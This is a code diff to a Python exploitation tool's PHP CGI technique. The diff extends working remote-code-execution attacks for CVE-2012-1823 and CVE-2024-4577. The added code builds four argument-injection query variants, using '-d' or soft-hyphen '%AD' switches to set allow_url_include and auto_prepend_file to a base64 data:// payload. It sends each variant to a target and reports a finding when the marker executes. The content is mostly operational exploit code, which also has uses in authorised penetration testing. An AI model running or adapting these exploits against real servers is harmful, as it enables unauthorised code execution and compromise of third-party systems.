@@ -38,7 +38,13 @@ class PhpCgiTechnique(BaseTechnique):
 
     def test(self, parts, injection_index, http_method, param_label=None):
         param_name = param_label or f'#{injection_index + 1}*'
+        return self._run_cgi_tests(param_name)
 
+    def test_parameterless(self):
+        """Test CGI argument injection without any LFI injection point."""
+        return self._run_cgi_tests('N/A')
+
+    def _run_cgi_tests(self, param_name):
         if self.config.backend_app not in ('php', 'all'):
             return None
 
@@ -85,20 +91,34 @@ class PhpCgiTechnique(BaseTechnique):
         data_uri = f'data://text/plain%3bbase64,{b64}'
         return marker, data_uri
 
-    def _build_cgi_query(self, data_uri, soft_hyphen=False):
-        """Build the CGI exploit query string.
+    def _build_cgi_queries(self, data_uri, soft_hyphen=False):
+        """Build CGI exploit query string variants to try.
 
         All ``=`` are encoded as ``%3d`` so the raw query string
         contains no literal ``=`` — PHP CGI only processes query
         strings as CLI arguments when no ``=`` is present.
 
-        Args:
-            data_uri: the ``data://`` URI with the PHP marker payload.
-            soft_hyphen: use ``%AD`` (CVE-2024-4577) instead of ``-``.
+        Returns a list of query strings to try in order:
+        1. allow_url_include=1 + auto_prepend_file
+        2. allow_url_include=1 + allow_url_fopen=1 + auto_prepend_file
+        3. auto_prepend_file only (no allow_url_include)
+        4. allow_url_fopen=1 + auto_prepend_file (no allow_url_include)
         """
         d = '%ADd' if soft_hyphen else '-d'
-        return (f'{d}+allow_url_include%3d1+'
-                f'{d}+auto_prepend_file%3d{data_uri}')
+        prefixes = [
+            f'{d}+allow_url_include%3d1',
+            f'{d}+allow_url_include%3d1+{d}+allow_url_fopen%3d1',
+            '',
+            f'{d}+allow_url_fopen%3d1',
+        ]
+        queries = []
+        for prefix in prefixes:
+            if prefix:
+                q = f'{prefix}+{d}+auto_prepend_file%3d{data_uri}'
+            else:
+                q = f'{d}+auto_prepend_file%3d{data_uri}'
+            queries.append((q, prefix))
+        return queries
 
     # ------------------------------------------------------------------
     # CVE-2012-1823: PHP CGI argument injection
@@ -135,31 +155,34 @@ class PhpCgiTechnique(BaseTechnique):
 
         # Step 2: attempt RCE via auto_prepend_file + data://
         marker, data_uri = self._build_marker_payload()
-        query = self._build_cgi_query(data_uri, soft_hyphen=False)
-        exploit_url = f'{base_url}?{query}'
+        queries = self._build_cgi_queries(data_uri, soft_hyphen=False)
 
         self.logger.info(
             "attempting CVE-2012-1823 RCE via "
             "auto_prepend_file + data://")
-        self.logger.payload(exploit_url)
 
-        resp2 = self.client.send_request(url_override=exploit_url)
-        if resp2 == 'Q':
-            return 'Q'
+        for query, cgi_prefix in queries:
+            exploit_url = f'{base_url}?{query}'
+            self.logger.payload(exploit_url)
 
-        if resp2 and resp2 != '' and marker in resp2.body:
-            self.logger.info(
-                f"target is vulnerable to CVE-2012-1823 — "
-                f"remote code execution achieved via PHP CGI "
-                f"argument injection + data:// inclusion!",
-                bold=True)
-            return Finding(
-                http_method='GET',
-                param_name=param_name,
-                technique_type='CVE-2012-1823 (PHP CGI)',
-                payload=query,
-                move=0,
-            )
+            resp2 = self.client.send_request(url_override=exploit_url)
+            if resp2 == 'Q':
+                return 'Q'
+
+            if resp2 and resp2 != '' and marker in resp2.body:
+                self.logger.info(
+                    f"target is vulnerable to CVE-2012-1823 — "
+                    f"remote code execution achieved via PHP CGI "
+                    f"argument injection + data:// inclusion!",
+                    bold=True)
+                return Finding(
+                    http_method='GET',
+                    param_name=param_name,
+                    technique_type='CVE-2012-1823 (PHP CGI)',
+                    payload=query,
+                    move=0,
+                    extra={'cgi_prefix': cgi_prefix},
+                )
 
         self.logger.info(
             "PHP CGI detected but CVE-2012-1823 RCE failed "
@@ -204,32 +227,37 @@ class PhpCgiTechnique(BaseTechnique):
 
         # Step 2: attempt RCE via soft hyphen bypass + data://
         marker, data_uri = self._build_marker_payload()
-        query = self._build_cgi_query(data_uri, soft_hyphen=True)
-        exploit_url = f'{origin}{cgi_path}?{query}'
+        queries = self._build_cgi_queries(data_uri, soft_hyphen=True)
 
         self.logger.info(
             "attempting CVE-2024-4577 RCE via "
             "soft hyphen bypass + data://")
-        self.logger.payload(exploit_url)
 
-        resp2 = self.client.send_request(url_override=exploit_url)
-        if resp2 == 'Q':
-            return 'Q'
+        for query, cgi_prefix in queries:
+            exploit_url = f'{origin}{cgi_path}?{query}'
+            self.logger.payload(exploit_url)
 
-        if resp2 and resp2 != '' and marker in resp2.body:
-            self.logger.info(
-                f"target is vulnerable to CVE-2024-4577 — "
-                f"remote code execution achieved via PHP CGI "
-                f"argument injection bypass (soft hyphen %%AD) "
-                f"+ data:// inclusion!", bold=True)
-            return Finding(
-                http_method='GET',
-                param_name=param_name,
-                technique_type='CVE-2024-4577 (PHP CGI)',
-                payload=query,
-                move=0,
-                extra={'cgi_path': cgi_path},
-            )
+            resp2 = self.client.send_request(url_override=exploit_url)
+            if resp2 == 'Q':
+                return 'Q'
+
+            if resp2 and resp2 != '' and marker in resp2.body:
+                self.logger.info(
+                    f"target is vulnerable to CVE-2024-4577 — "
+                    f"remote code execution achieved via PHP CGI "
+                    f"argument injection bypass (soft hyphen %%AD) "
+                    f"+ data:// inclusion!", bold=True)
+                return Finding(
+                    http_method='GET',
+                    param_name=param_name,
+                    technique_type='CVE-2024-4577 (PHP CGI)',
+                    payload=query,
+                    move=0,
+                    extra={
+                        'cgi_path': cgi_path,
+                        'cgi_prefix': cgi_prefix,
+                    },
+                )
 
         self.logger.info(
             "php-cgi.exe found but CVE-2024-4577 RCE failed")
